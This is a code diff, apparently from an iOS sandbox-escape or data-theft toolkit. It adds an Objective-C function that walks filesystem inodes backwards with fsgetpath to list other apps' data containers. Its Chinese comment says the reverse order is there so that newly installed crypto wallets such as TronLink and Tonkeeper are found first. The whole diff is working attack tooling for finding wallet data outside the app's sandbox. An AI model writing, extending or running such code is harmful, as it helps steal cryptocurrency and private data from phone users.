@@ -3038,3 +3038,76 @@ int64_t sbx_issue_file_to_self(const char *cls, const char *path)
     sbx_log(@"issue_self: cls=%s path=%s handle=%lld", cls ? cls : "?", path, (long long)handle);
     return handle;
 }
+
+// Step219：倒序 inode 扫描（从 baseline 往下）。
+// 容器 inode 按安装时间递增，新装的钱包（TronLink / Tonkeeper）在最上面；
+// 正序扫描在时间预算内根本扫不到，倒序则第一批就能命中。
+NSString *wq_direct_scan_containers_desc(NSString *root, NSString *component,
+                                         int maxContainers, double budgetSeconds,
+                                         int *outScanned, int *outFound)
+{
+    if (root.length == 0) root = @"/private/var/mobile/Containers/Data/Application";
+    if (component.length == 0) component = @"Application";
+    if (maxContainers <= 0) maxContainers = 512;
+    if (budgetSeconds <= 0) budgetSeconds = 60.0;
+    if (outScanned) *outScanned = 0;
+    if (outFound) *outFound = 0;
+
+    struct statfs sfs; memset(&sfs, 0, sizeof(sfs));
+    if (statfs(root.fileSystemRepresentation, &sfs) != 0) return nil;
+    fsid_t fsid = sfs.f_fsid;
+
+    uint64_t baseline = g_lastBaselineIno;
+    if (baseline == 0) {
+        // 没有 baseline 时用临时文件的 inode 当高水位
+        NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:
+                         [NSString stringWithFormat:@"wqdesc-%u", arc4random()]];
+        if ([[NSData data] writeToFile:tmp atomically:YES]) {
+            struct stat st;
+            if (stat(tmp.fileSystemRepresentation, &st) == 0) baseline = (uint64_t)st.st_ino;
+            [[NSFileManager defaultManager] removeItemAtPath:tmp error:nil];
+        }
+        if (baseline == 0) baseline = 0x800000ULL;
+    }
+
+    NSString *rootPriv = [root hasPrefix:@"/private/"] ? root : [@"/private" stringByAppendingString:root];
+    NSString *rootBare = [root hasPrefix:@"/private"] ? [root substringFromIndex:@"/private".length] : root;
+    NSString *marker = [NSString stringWithFormat:@"/%@/", component];
+    const char *markerC = marker.UTF8String;
+    char buf[MAXPATHLEN];
+    NSMutableArray<NSString *> *paths = [NSMutableArray array];
+    NSMutableSet<NSString *> *seen = [NSMutableSet set];
+    int scanned = 0, found = 0;
+    NSTimeInterval start = [NSDate timeIntervalSinceReferenceDate];
+
+    for (uint64_t ino = baseline; ino > 0; ino--) {
+        if ((ino & 0x3FFFF) == 0 &&
+            [NSDate timeIntervalSinceReferenceDate] - start > budgetSeconds) break;
+        ssize_t n = fsgetpath(buf, sizeof(buf), &fsid, ino);
+        if (n <= 0) continue;
+        scanned++;
+        if (!strstr(buf, markerC)) continue;
+        NSString *p = [NSString stringWithUTF8String:buf];
+        if (!p) continue;
+        if (![p hasPrefix:rootPriv] && ![p hasPrefix:rootBare]) continue;
+        NSArray<NSString *> *comp = [p pathComponents];
+        NSUInteger idx = [comp indexOfObject:component];
+        if (idx == NSNotFound || idx + 2 >= comp.count) continue;
+        NSString *uuid = comp[idx + 1];
+        if (uuid.length < 30) continue;
+        NSString *prefix = [p hasPrefix:@"/private/"] ? rootPriv : rootBare;
+        NSString *rp = [prefix stringByAppendingPathComponent:uuid];
+        if ([seen containsObject:rp]) continue;
+        [seen addObject:rp];
+        [paths addObject:rp];
+        found++;
+        if (found >= maxContainers) break;
+    }
+    if (outScanned) *outScanned = scanned;
+    if (outFound) *outFound = found;
+    sbx_log(@"sweep-desc: root=%@ found=%d inodes=%d baseline=%llu ms=%d",
+            root, found, scanned, baseline,
+            (int)(([NSDate timeIntervalSinceReferenceDate] - start) * 1000));
+    if (paths.count == 0) return nil;
+    return [paths componentsJoinedByString:@"\n"];
+}
